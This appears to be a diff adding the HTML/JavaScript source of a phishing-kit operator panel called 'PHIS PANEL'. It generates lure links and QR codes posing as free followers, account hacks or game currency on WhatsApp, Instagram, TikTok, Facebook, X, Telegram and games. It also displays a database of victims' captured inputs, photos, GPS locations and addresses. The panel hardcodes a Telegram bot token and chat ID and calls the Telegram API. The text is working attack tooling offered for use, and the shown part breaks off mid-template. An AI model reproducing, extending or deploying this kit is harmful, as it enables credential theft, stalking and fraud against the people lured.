@@ -1,0 +1,1652 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>PHIS PANEL • COMPLETE DATA</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        /* ===== THEME SYSTEM ===== */
+        :root {
+            --bg-primary: #0f0719;
+            --bg-secondary: #1a1029;
+            --bg-card: #231537;
+            --accent: #9d4edd;
+            --accent-light: #b47ae0;
+            --accent-dark: #7b2cbf;
+            --text: #ffffff;
+            --text-secondary: #c4b5e0;
+            --border: rgba(157, 78, 221, 0.3);
+            --shadow: 0 20px 40px rgba(157, 78, 221, 0.2);
+            --gradient: linear-gradient(135deg, #9d4edd, #7b2cbf);
+            --success: #00a884;
+            --danger: #ff4444;
+            --warning: #ffaa00;
+        }
+
+        /* 10 PREMIUM THEMES */
+        body.theme-purple { --accent: #9d4edd; --gradient: linear-gradient(135deg, #9d4edd, #7b2cbf); }
+        body.theme-blue { --accent: #00b4d8; --gradient: linear-gradient(135deg, #00b4d8, #0077b6); }
+        body.theme-dark { --accent: #64ffda; --gradient: linear-gradient(135deg, #64ffda, #00bfa6); }
+        body.theme-light { --accent: #0f172a; --gradient: linear-gradient(135deg, #0f172a, #334155); --text: #0f172a; --text-secondary: #334155; }
+        body.theme-green { --accent: #38b000; --gradient: linear-gradient(135deg, #38b000, #008000); }
+        body.theme-orange { --accent: #f48c06; --gradient: linear-gradient(135deg, #f48c06, #f25c05); }
+        body.theme-pink { --accent: #ff70a6; --gradient: linear-gradient(135deg, #ff70a6, #ff4d8c); }
+        body.theme-midnight { --accent: #4361ee; --gradient: linear-gradient(135deg, #4361ee, #3a0ca3); }
+        body.theme-neon { --accent: #00f5d4; --gradient: linear-gradient(135deg, #00f5d4, #00bbaa); }
+        body.theme-gold { --accent: #ffb703; --gradient: linear-gradient(135deg, #ffb703, #fb8500); }
+
+        body {
+            background: var(--bg-primary);
+            color: var(--text);
+            min-height: 100vh;
+            padding: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+
+        /* ===== THEME PICKER ===== */
+        .theme-panel {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border);
+            border-radius: 60px;
+            padding: 12px;
+            margin-bottom: 30px;
+            display: inline-flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .theme-dot {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            cursor: pointer;
+            transition: all 0.3s;
+            border: 2px solid transparent;
+        }
+
+        .theme-dot:hover {
+            transform: scale(1.2);
+            border-color: white;
+        }
+
+        .theme-dot.purple { background: #9d4edd; }
+        .theme-dot.blue { background: #00b4d8; }
+        .theme-dot.dark { background: #64ffda; }
+        .theme-dot.light { background: #0f172a; }
+        .theme-dot.green { background: #38b000; }
+        .theme-dot.orange { background: #f48c06; }
+        .theme-dot.pink { background: #ff70a6; }
+        .theme-dot.midnight { background: #4361ee; }
+        .theme-dot.neon { background: #00f5d4; }
+        .theme-dot.gold { background: #ffb703; }
+
+        /* ===== HEADER ===== */
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            flex-wrap: wrap;
+            gap: 20px;
+            margin-bottom: 30px;
+        }
+
+        .header h1 {
+            font-size: 3rem;
+            font-weight: 800;
+            background: var(--gradient);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        /* ===== STATS GRID ===== */
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(6, 1fr);
+            gap: 15px;
+            margin-bottom: 30px;
+        }
+
+        .stat-card {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border);
+            border-radius: 20px;
+            padding: 20px 15px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+
+        .stat-card:hover {
+            transform: translateY(-5px);
+            border-color: var(--accent);
+            box-shadow: 0 10px 20px var(--accent)20;
+        }
+
+        .stat-value {
+            font-size: 2rem;
+            font-weight: 800;
+            color: var(--accent);
+        }
+
+        .stat-label {
+            color: var(--text-secondary);
+            font-size: 0.8rem;
+            margin-top: 5px;
+        }
+
+        /* ===== MAIN GRID ===== */
+        .main-grid {
+            display: grid;
+            grid-template-columns: 1fr 1.5fr;
+            gap: 25px;
+            margin-bottom: 30px;
+        }
+
+        /* ===== CARDS ===== */
+        .card {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border);
+            border-radius: 30px;
+            padding: 25px;
+            transition: all 0.3s;
+        }
+
+        .card:hover {
+            border-color: var(--accent);
+            box-shadow: 0 20px 40px var(--accent)20;
+        }
+
+        .card-header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid var(--border);
+        }
+
+        .card-header i {
+            font-size: 1.8rem;
+            color: var(--accent);
+        }
+
+        .card-header h2 {
+            font-size: 1.3rem;
+            font-weight: 600;
+        }
+
+        /* ===== MODE GRID ===== */
+        .mode-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin-bottom: 20px;
+        }
+
+        .mode-btn {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 15px;
+            padding: 15px 5px;
+            color: var(--text-secondary);
+            cursor: pointer;
+            text-align: center;
+            transition: all 0.3s;
+        }
+
+        .mode-btn i {
+            font-size: 1.3rem;
+            display: block;
+            margin-bottom: 5px;
+            color: var(--accent);
+        }
+
+        .mode-btn:hover {
+            background: var(--accent)20;
+            border-color: var(--accent);
+        }
+
+        .mode-btn.active {
+            background: var(--gradient);
+            color: white;
+        }
+
+        .mode-btn.active i {
+            color: white;
+        }
+
+        /* ===== METHOD GRID ===== */
+        .method-grid {
+            display: grid;
+            grid-template-columns: repeat(5, 1fr);
+            gap: 8px;
+            margin: 15px 0;
+            max-height: 200px;
+            overflow-y: auto;
+            padding: 5px;
+        }
+
+        .method-grid::-webkit-scrollbar {
+            width: 5px;
+        }
+
+        .method-grid::-webkit-scrollbar-track {
+            background: var(--bg-card);
+            border-radius: 10px;
+        }
+
+        .method-grid::-webkit-scrollbar-thumb {
+            background: var(--accent);
+            border-radius: 10px;
+        }
+
+        .method-item {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 10px 3px;
+            text-align: center;
+            font-size: 0.7rem;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .method-item:hover {
+            border-color: var(--accent);
+            background: var(--accent)20;
+        }
+
+        .method-item.active {
+            background: var(--gradient);
+            color: white;
+            border-color: transparent;
+        }
+
+        /* ===== LINK SECTION ===== */
+        .link-container {
+            background: var(--bg-card);
+            border-radius: 50px;
+            padding: 5px;
+            display: flex;
+            margin: 20px 0;
+            border: 2px solid var(--border);
+        }
+
+        .link-container input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            padding: 15px 20px;
+            color: var(--accent);
+            font-size: 0.9rem;
+            outline: none;
+            font-family: monospace;
+        }
+
+        .btn-group {
+            display: flex;
+            gap: 8px;
+            margin-top: 15px;
+            flex-wrap: wrap;
+        }
+
+        .btn {
+            flex: 1;
+            min-width: 80px;
+            padding: 12px;
+            border: none;
+            border-radius: 50px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+        }
+
+        .btn-primary {
+            background: var(--gradient);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            transform: scale(1.02);
+            box-shadow: 0 10px 20px var(--accent)40;
+        }
+
+        .btn-secondary {
+            background: var(--bg-card);
+            color: var(--text);
+            border: 1px solid var(--border);
+        }
+
+        .btn-secondary:hover {
+            border-color: var(--accent);
+            color: var(--accent);
+        }
+
+        /* ===== BOT STATUS ===== */
+        .bot-status {
+            background: var(--bg-card);
+            border-radius: 20px;
+            padding: 20px;
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border: 1px solid var(--border);
+        }
+
+        .status-indicator {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .status-dot {
+            width: 12px;
+            height: 12px;
+            border-radius: 50%;
+            background: var(--success);
+            animation: pulse 1.5s infinite;
+        }
+
+        .status-dot.offline {
+            background: var(--danger);
+            animation: none;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+
+        /* ===== QR MODAL ===== */
+        .qr-modal {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0,0,0,0.8);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+            backdrop-filter: blur(10px);
+        }
+
+        .qr-content {
+            background: var(--bg-secondary);
+            border: 2px solid var(--accent);
+            border-radius: 40px;
+            padding: 30px;
+            text-align: center;
+            max-width: 400px;
+            width: 90%;
+            animation: zoomIn 0.3s;
+        }
+
+        @keyframes zoomIn {
+            from { transform: scale(0.8); opacity: 0; }
+            to { transform: scale(1); opacity: 1; }
+        }
+
+        #qrcode {
+            background: white;
+            padding: 20px;
+            border-radius: 20px;
+            margin: 20px 0;
+            display: flex;
+            justify-content: center;
+        }
+
+        .qr-footer {
+            margin-top: 20px;
+            color: var(--text-secondary);
+            font-size: 0.8rem;
+        }
+
+        /* ===== TARGET LIST ===== */
+        .target-list {
+            max-height: 600px;
+            overflow-y: auto;
+            padding-right: 5px;
+        }
+
+        .target-list::-webkit-scrollbar {
+            width: 5px;
+        }
+
+        .target-list::-webkit-scrollbar-track {
+            background: var(--bg-card);
+            border-radius: 10px;
+        }
+
+        .target-list::-webkit-scrollbar-thumb {
+            background: var(--accent);
+            border-radius: 10px;
+        }
+
+        .target-item {
+            background: var(--bg-card);
+            border-left: 4px solid var(--accent);
+            border-radius: 20px;
+            padding: 20px;
+            margin-bottom: 15px;
+            transition: all 0.3s;
+            animation: slideIn 0.3s;
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateX(-20px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        .target-item:hover {
+            transform: translateX(5px);
+            box-shadow: 0 10px 20px var(--accent)20;
+        }
+
+        .target-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 12px;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+
+        .target-platform {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-weight: 600;
+        }
+
+        .target-platform i {
+            color: var(--accent);
+            font-size: 1.2rem;
+        }
+
+        .target-method {
+            background: var(--accent)20;
+            color: var(--accent);
+            padding: 5px 12px;
+            border-radius: 30px;
+            font-size: 0.75rem;
+            font-weight: 600;
+        }
+
+        .target-main {
+            margin-bottom: 15px;
+        }
+
+        .target-main .label {
+            color: var(--text-secondary);
+            font-size: 0.7rem;
+        }
+
+        .target-main .value {
+            font-weight: 600;
+            font-size: 1.1rem;
+            word-break: break-word;
+        }
+
+        .target-time {
+            color: var(--text-secondary);
+            font-size: 0.75rem;
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        /* Data Sections */
+        .data-section {
+            margin: 15px 0;
+            padding: 15px 0;
+            border-top: 1px solid var(--border);
+            border-bottom: 1px solid var(--border);
+        }
+
+        .section-title {
+            color: var(--accent);
+            font-weight: 600;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 0.95rem;
+        }
+
+        .data-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 12px;
+        }
+
+        .data-item {
+            font-size: 0.85rem;
+        }
+
+        .data-item .label {
+            color: var(--text-secondary);
+            font-size: 0.65rem;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .data-item .value {
+            font-weight: 500;
+            word-break: break-word;
+        }
+
+        /* Address Section */
+        .address-section {
+            background: var(--bg-secondary);
+            border-radius: 15px;
+            padding: 15px;
+            margin: 15px 0;
+            border: 1px solid var(--border);
+        }
+
+        .address-title {
+            color: var(--accent);
+            font-weight: 600;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .address-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+        }
+
+        .address-item {
+            font-size: 0.8rem;
+        }
+
+        .address-item .label {
+            color: var(--text-secondary);
+            font-size: 0.6rem;
+        }
+
+        .address-item .value {
+            font-weight: 500;
+        }
+
+        /* Navigation Links */
+        .nav-links {
+            display: flex;
+            gap: 10px;
+            margin: 15px 0;
+            flex-wrap: wrap;
+        }
+
+        .nav-link {
+            flex: 1;
+            min-width: 100px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 30px;
+            padding: 10px;
+            text-align: center;
+            font-size: 0.8rem;
+            color: var(--text);
+            text-decoration: none;
+            transition: all 0.3s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+        }
+
+        .nav-link:hover {
+            border-color: var(--accent);
+            color: var(--accent);
+        }
+
+        /* Photos */
+        .photo-badge {
+            display: inline-flex;
+            align-items: center;
+            gap: 5px;
+            background: var(--accent)20;
+            color: var(--accent);
+            padding: 5px 12px;
+            border-radius: 30px;
+            font-size: 0.8rem;
+            margin: 10px 0;
+        }
+
+        /* Action Buttons */
+        .target-actions {
+            display: flex;
+            gap: 8px;
+            margin-top: 15px;
+            flex-wrap: wrap;
+        }
+
+        .action-btn {
+            flex: 1;
+            min-width: 80px;
+            background: var(--bg-secondary);
+            border: 1px solid var(--border);
+            border-radius: 30px;
+            padding: 10px;
+            color: var(--text);
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 0.8rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+        }
+
+        .action-btn:hover {
+            border-color: var(--accent);
+            color: var(--accent);
+        }
+
+        /* Filter Section */
+        .filter-section {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+            flex-wrap: wrap;
+        }
+
+        .filter-input {
+            flex: 1;
+            min-width: 200px;
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 50px;
+            padding: 15px 20px;
+            color: var(--text);
+            outline: none;
+        }
+
+        .filter-input:focus {
+            border-color: var(--accent);
+        }
+
+        .filter-select {
+            background: var(--bg-card);
+            border: 1px solid var(--border);
+            border-radius: 50px;
+            padding: 15px 25px;
+            color: var(--text);
+            outline: none;
+            cursor: pointer;
+        }
+
+        /* Refresh Indicator */
+        .refresh-indicator {
+            position: fixed;
+            bottom: 30px;
+            right: 30px;
+            background: var(--gradient);
+            color: white;
+            padding: 15px 30px;
+            border-radius: 60px;
+            font-weight: 700;
+            display: none;
+            align-items: center;
+            gap: 10px;
+            z-index: 9999;
+            animation: slideUp 0.3s;
+            box-shadow: 0 10px 30px var(--accent);
+        }
+
+        @keyframes slideUp {
+            from { transform: translateY(100px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+
+        .footer {
+            margin-top: 50px;
+            text-align: center;
+            color: var(--text-secondary);
+            font-size: 0.9rem;
+            padding: 20px;
+            border-top: 1px solid var(--border);
+        }
+
+        /* Responsive */
+        @media (max-width: 1200px) {
+            .main-grid {
+                grid-template-columns: 1fr;
+            }
+            .stats-grid {
+                grid-template-columns: repeat(3, 1fr);
+            }
+        }
+
+        @media (max-width: 768px) {
+            .stats-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            .mode-grid {
+                grid-template-columns: repeat(4, 1fr);
+            }
+            .data-grid {
+                grid-template-columns: 1fr;
+            }
+            .address-grid {
+                grid-template-columns: 1fr;
+            }
+        }
+
+        @media (max-width: 480px) {
+            .stats-grid {
+                grid-template-columns: 1fr;
+            }
+            .mode-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            .method-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            .btn-group {
+                flex-direction: column;
+            }
+        }
+    </style>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+    <script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"></script>
+</head>
+<body class="theme-purple">
+    <!-- QR Modal -->
+    <div class="qr-modal" id="qrModal" onclick="if(event.target === this) closeQR()">
+        <div class="qr-content">
+            <h3 style="color: var(--accent);" id="qrTitle">✨ SCAN QR</h3>
+            <div id="qrcode"></div>
+            <div class="qr-footer">
+                <i class="fas fa-shield-alt"></i> Secure Link • PHIS PANEL
+            </div>
+            <button class="btn btn-primary" style="width: 100%; margin-top: 20px;" onclick="closeQR()">
+                <i class="fas fa-check"></i> CLOSE
+            </button>
+        </div>
+    </div>
+
+    <!-- Refresh Indicator -->
+    <div class="refresh-indicator" id="refreshIndicator">
+        <i class="fas fa-sync fa-spin"></i> <span id="refreshMsg">NEW TARGET</span>
+    </div>
+
+    <div class="container">
+        <!-- Header with Theme Picker -->
+        <div class="header">
+            <div>
+                <h1>⚡ PHIS PANEL</h1>
+                <p style="color: var(--text-secondary);">Complete Data Display • All Fields</p>
+            </div>
+            
+            <div class="theme-panel">
+                <div class="theme-dot purple" onclick="setTheme('purple')" title="Royal Purple"></div>
+                <div class="theme-dot blue" onclick="setTheme('blue')" title="Ocean Blue"></div>
+                <div class="theme-dot dark" onclick="setTheme('dark')" title="Dark Mode"></div>
+                <div class="theme-dot light" onclick="setTheme('light')" title="Light Mode"></div>
+                <div class="theme-dot green" onclick="setTheme('green')" title="Cyber Green"></div>
+                <div class="theme-dot orange" onclick="setTheme('orange')" title="Sunset Orange"></div>
+                <div class="theme-dot pink" onclick="setTheme('pink')" title="Pink Dream"></div>
+                <div class="theme-dot midnight" onclick="setTheme('midnight')" title="Midnight Black"></div>
+                <div class="theme-dot neon" onclick="setTheme('neon')" title="Neon Cyber"></div>
+                <div class="theme-dot gold" onclick="setTheme('gold')" title="Gold Royal"></div>
+            </div>
+        </div>
+
+        <!-- Stats Grid -->
+        <div class="stats-grid">
+            <div class="stat-card">
+                <div class="stat-value" id="totalTargets">0</div>
+                <div class="stat-label">Total Targets</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="totalToday">0</div>
+                <div class="stat-label">Today</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="totalPhotos">0</div>
+                <div class="stat-label">Photos</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="totalGPS">0</div>
+                <div class="stat-label">GPS Fixed</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="totalAddress">0</div>
+                <div class="stat-label">Full Address</div>
+            </div>
+            <div class="stat-card">
+                <div class="stat-value" id="activeNow">0</div>
+                <div class="stat-label">Active Now</div>
+            </div>
+        </div>
+
+        <!-- Main Grid -->
+        <div class="main-grid">
+            <!-- Left Panel - Link Generator -->
+            <div class="card">
+                <div class="card-header">
+                    <i class="fas fa-qrcode"></i>
+                    <h2>Link Generator</h2>
+                </div>
+
+                <!-- Mode Selector - 8 Platforms -->
+                <div class="mode-grid">
+                    <div class="mode-btn active" onclick="setMode('wa')" id="mode-wa">
+                        <i class="fab fa-whatsapp"></i> WA
+                    </div>
+                    <div class="mode-btn" onclick="setMode('ig')" id="mode-ig">
+                        <i class="fab fa-instagram"></i> IG
+                    </div>
+                    <div class="mode-btn" onclick="setMode('tiktok')" id="mode-tiktok">
+                        <i class="fab fa-tiktok"></i> TT
+                    </div>
+                    <div class="mode-btn" onclick="setMode('fb')" id="mode-fb">
+                        <i class="fab fa-facebook"></i> FB
+                    </div>
+                    <div class="mode-btn" onclick="setMode('x')" id="mode-x">
+                        <i class="fab fa-x-twitter"></i> X
+                    </div>
+                    <div class="mode-btn" onclick="setMode('tele')" id="mode-tele">
+                        <i class="fab fa-telegram"></i> TG
+                    </div>
+                    <div class="mode-btn" onclick="setMode('game')" id="mode-game">
+                        <i class="fas fa-gamepad"></i> GAME
+                    </div>
+                    <div class="mode-btn" onclick="setMode('all')" id="mode-all">
+                        <i class="fas fa-globe"></i> ALL
+                    </div>
+                </div>
+
+                <!-- Method Grid (10 Methods per Platform) -->
+                <div class="method-grid" id="methodGrid"></div>
+
+                <!-- Link Display -->
+                <div class="link-container">
+                    <input type="text" id="link" readonly value="https://...">
+                </div>
+
+                <!-- Action Buttons -->
+                <div class="btn-group">
+                    <button class="btn btn-primary" onclick="copyLink()">
+                        <i class="fas fa-copy"></i> COPY
+                    </button>
+                    <button class="btn btn-primary" onclick="generateQR()">
+                        <i class="fas fa-qrcode"></i> QR
+                    </button>
+                    <button class="btn btn-primary" onclick="resetLink()">
+                        <i class="fas fa-sync"></i> RESET
+                    </button>
+                </div>
+
+                <!-- Bot Status -->
+                <div class="bot-status">
+                    <div class="status-indicator">
+                        <div class="status-dot" id="statusDot"></div>
+                        <span id="botStatus">Checking...</span>
+                    </div>
+                    <button class="btn btn-secondary" style="padding: 8px 20px;" onclick="testBot()">
+                        <i class="fab fa-telegram"></i> TEST
+                    </button>
+                </div>
+            </div>
+
+            <!-- Right Panel - Target Database -->
+            <div class="card">
+                <div class="card-header">
+                    <i class="fas fa-database"></i>
+                    <h2>Target Database</h2>
+                    <div style="margin-left: auto; display: flex; gap: 10px;">
+                        <button class="btn btn-secondary" style="padding: 8px 15px;" onclick="forceRefresh()">
+                            <i class="fas fa-sync"></i>
+                        </button>
+                        <button class="btn btn-secondary" style="padding: 8px 15px; background: var(--danger); color: white;" onclick="clearAll()">
+                            <i class="fas fa-trash"></i>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- Filters -->
+                <div class="filter-section">
+                    <input type="text" class="filter-input" id="searchInput" placeholder="🔍 Search targets...">
+                    <select class="filter-select" id="filterMode">
+                        <option value="all">All Platforms</option>
+                        <option value="wa">WhatsApp</option>
+                        <option value="ig">Instagram</option>
+                        <option value="tiktok">TikTok</option>
+                        <option value="fb">Facebook</option>
+                        <option value="x">X / Twitter</option>
+                        <option value="tele">Telegram</option>
+                        <option value="game">Game Hack</option>
+                        <option value="all">All in One</option>
+                    </select>
+                </div>
+
+                <!-- Target List -->
+                <div class="target-list" id="targetList"></div>
+            </div>
+        </div>
+
+        <!-- Footer -->
+        <div class="footer">
+            <p>PHIS PANEL • Complete Data Display • 10 Themes • 80 Methods</p>
+        </div>
+    </div>
+
+    <script>
+        // ===========================================
+        // KONFIGURASI
+        // ===========================================
+        const BOT_TOKEN = '8440704614:AAEjvf35zB3VaE_nQGHR-vLMUZbfvY1y61A';
+        const CHAT_ID = '7887638257';
+        const BASE_LINK = window.location.origin + '/index.html';
+
+        let targets = JSON.parse(localStorage.getItem('phis_targets') || '[]');
+        let currentMode = 'wa';
+        let currentMethod = 1;
+
+        // Mode configurations - 8 Platforms with 10 methods each
+        const modes = {
+            wa: { name: 'WHATSAPP', icon: 'fab fa-whatsapp', methods: ['Bug Crash','Sadap Chat','Clone Akun','Backup Data','Freeze','Spam Bug','Ghost Mode','Infinite Loop','Remote Access','Steal Session'] },
+            ig: { name: 'INSTAGRAM', icon: 'fab fa-instagram', methods: ['Free Followers','Free Likes','Free Views','Hack Akun','Sadap DM','Story Views','Clone Profile','Bruteforce','Session Grab','Unfollow All'] },
+            tiktok: { name: 'TIKTOK', icon: 'fab fa-tiktok', methods: ['Free Followers','Free Likes','Free Views','Viral Hack','Coins Hack','Account Clone','Comment Bot','Live Views','DM Hack','Unfollow Tool'] },
+            fb: { name: 'FACEBOOK', icon: 'fab fa-facebook', methods: ['Free Followers','Free Likes','Hack Akun','Sadap Chat','Clone Profile','Bruteforce','Cookie Grab','Free Reactions','Marketplace Hack','Unfriend All'] },
+            x: { name: 'X', icon: 'fab fa-x-twitter', methods: ['Free Followers','Free Likes','Free Retweets','Hack Akun','Sadap DM','Trending Hack','Unfollow Tool','Bot Follow','Views Bot','Session Grab'] },
+            tele: { name: 'TELEGRAM', icon: 'fab fa-telegram', methods: ['Free Members','Free Views','Hack Akun','Sadap Chat','Clone Channel','Spam Bug','Ghost Join','Session Grab','Member Scrape','Auto Post'] },
+            game: { name: 'GAME', icon: 'fas fa-gamepad', methods: ['ML Diamond','FF Diamond','Roblox Robux','PUBG UC','CODM CP','Genshin Primogems','Free Fire Skin','ML Skin','Valorant VP','Account Steal'] },
+            all: { name: 'ALL', icon: 'fas fa-globe', methods: ['Multi Exploit','Mass Attack','Auto Phish','Data Steal','Remote Access','Keylogger','Screen Capture','Webcam Hack','Microphone','Location Track'] }
+        };
+
+        // ===========================================
+        // THEME SYSTEM
+        // ===========================================
+        function setTheme(theme) {
+            document.body.className = 'theme-' + theme;
+            localStorage.setItem('panelTheme', theme);
+        }
+
+        let savedTheme = localStorage.getItem('panelTheme');
+        if (savedTheme) setTheme(savedTheme);
+
+        // ===========================================
+        // UI FUNCTIONS
+        // ===========================================
+        function setMode(mode) {
+            currentMode = mode;
+            currentMethod = 1;
+            
+            document.querySelectorAll('.mode-btn').forEach(b => b.classList.remove('active'));
+            document.getElementById('mode-' + mode).classList.add('active');
+            
+            updateMethodGrid();
+            updateLink();
+        }
+
+        function updateMethodGrid() {
+            let methods = modes[currentMode].methods;
+            let html = '';
+            methods.forEach((m, i) => {
+                html += `<div class="method-item ${i === 0 ? 'active' : ''}" onclick="setMethod(${i+1})">${m}</div>`;
+            });
+            document.getElementById('methodGrid').innerHTML = html;
+        }
+
+        function setMethod(method) {
+            currentMethod = method;
+            document.querySelectorAll('.method-item').forEach((el, i) => {
+                if (i+1 === method) el.classList.add('active');
+                else el.classList.remove('active');
+            });
+            updateLink();
+        }
+
+        function updateLink() {
+            let timestamp = Date.now();
+            let link = BASE_LINK + '?mode=' + currentMode + '&method=' + currentMethod + '&t=' + timestamp;
+            document.getElementById('link').value = link;
+        }
+
+        function copyLink() {
+            let link = document.getElementById('link').value;
+            navigator.clipboard.writeText(link);
+            showRefresh('✅ Link copied');
+        }
+
+        function resetLink() {
+            updateLink();
+            showRefresh('🔄 Link reset');
+        }
+
+        // ===========================================
+        // QR GENERATOR
+        // ===========================================
+        function generateQR() {
+            let link = document.getElementById('link').value;
+            document.getElementById('qrTitle').innerHTML = `✨ ${modes[currentMode].name} QR`;
+            
+            let qrDiv = document.getElementById('qrcode');
+            qrDiv.innerHTML = '';
+            
+            new QRCode(qrDiv, {
+                text: link,
+                width: 250,
+                height: 250,
+                colorDark: document.body.classList.contains('theme-light') ? "#0f172a" : "#ffffff",
+                colorLight: document.body.classList.contains('theme-light') ? "#ffffff" : "#000000",
+                correctLevel: QRCode.CorrectLevel.H
+            });
+            
+            document.getElementById('qrModal').style.display = 'flex';
+        }
+
+        function closeQR() {
+            document.getElementById('qrModal').style.display = 'none';
+        }
+
+        // ===========================================
+        // TELEGRAM BOT
+        // ===========================================
+        async function testBot() {
+            let statusEl = document.getElementById('botStatus');
+            let dotEl = document.getElementById('statusDot');
+            
+            statusEl.innerHTML = 'Testing...';
+            
+            try {
+                let res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getMe`);
+                let data = await res.json();
+                
+                if (data.ok) {
+                    statusEl.innerHTML = '✅ Online';
+                    dotEl.className = 'status-dot';
+                    
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ 
+                            chat_id: CHAT_ID, 
+                            text: '📊 PHIS PANEL\n✅ Admin panel connected\n🚀 Complete data display active'
+                        })
+                    });
+                    
+                    showRefresh('✅ Bot connected');
+                } else {
+                    statusEl.innerHTML = '❌ Offline';
+                    dotEl.className = 'status-dot offline';
+                }
+            } catch {
+                statusEl.innerHTML = '❌ Error';
+                dotEl.className = 'status-dot offline';
+            }
+        }
+
+        // ===========================================
+        // TARGET DISPLAY - COMPLETE WITH ALL FIELDS
+        // ===========================================
+        function displayTargets() {
+            let search = document.getElementById('searchInput').value.toLowerCase();
+            let filter = document.getElementById('filterMode').value;
+            
+            let filtered = targets.filter(t => {
+                if (filter !== 'all' && t.mode !== filter) return false;
+                if (search && !JSON.stringify(t).toLowerCase().includes(search)) return false;
+                return true;
+            });
+            
+            if (filtered.length === 0) {
+                document.getElementById('targetList').innerHTML = `
+                    <div style="text-align: center; padding: 50px; color: var(--text-secondary);">
+                        <i class="fas fa-database" style="font-size: 4rem; margin-bottom: 20px; opacity: 0.5;"></i>
+                        <p>No targets yet</p>
+                    </div>
+                `;
+                return;
+            }
+            
+            let html = '';
+            filtered.slice(0, 20).forEach(t => {
+                let cfg = modes[t.mode] || modes.wa;
+                
+                html += `
+                    <div class="target-item">
+                        <div class="target-header">
+                            <div class="target-platform">
+                                <i class="${cfg.icon}"></i>
+                                <span>${cfg.name}</span>
+                            </div>
+                            <div class="target-method">${t.method || 'Bug'}</div>
+                        </div>
+                        
+                        <div class="target-main">
+                            <div class="label">TARGET</div>
+                            <div class="value">${t.target || 'Unknown'}</div>
+                        </div>
+                        
+                        <div class="target-time">
+                            <i class="fas fa-clock"></i> ${t.waktu}
+                        </div>
+                        
+                        <!-- INPUT DATA -->
+                        <div class="data-section">
+                            <div class="section-title">
+                                <i class="fas fa-keyboard"></i> INPUT DATA
+                            </div>
+                            <div class="data-grid">
+                                ${t.inputs ? Object.entries(t.inputs).map(([key, val]) => `
+                                    <div class="data-item">
+                                        <div class="label">${key}</div>
+                                        <div class="value">${val}</div>
+                                    </div>
+                                `).join('') : ''}
+                            </div>
